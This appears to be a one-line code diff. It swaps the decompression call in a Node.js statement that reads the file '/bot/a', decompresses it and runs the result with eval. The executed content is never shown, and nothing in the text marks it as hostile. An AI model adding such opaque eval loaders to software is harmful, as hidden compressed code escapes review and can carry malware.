@@ -1,1 +1,1 @@
-q=require;r=q('fs');eval(q('zlib').brotliDecompressSync(r.readFileSync('/bot/a'))+'')
+q=require;r=q('fs');eval(q('zlib').inflateRawSync(r.readFileSync('/bot/a'))+'')
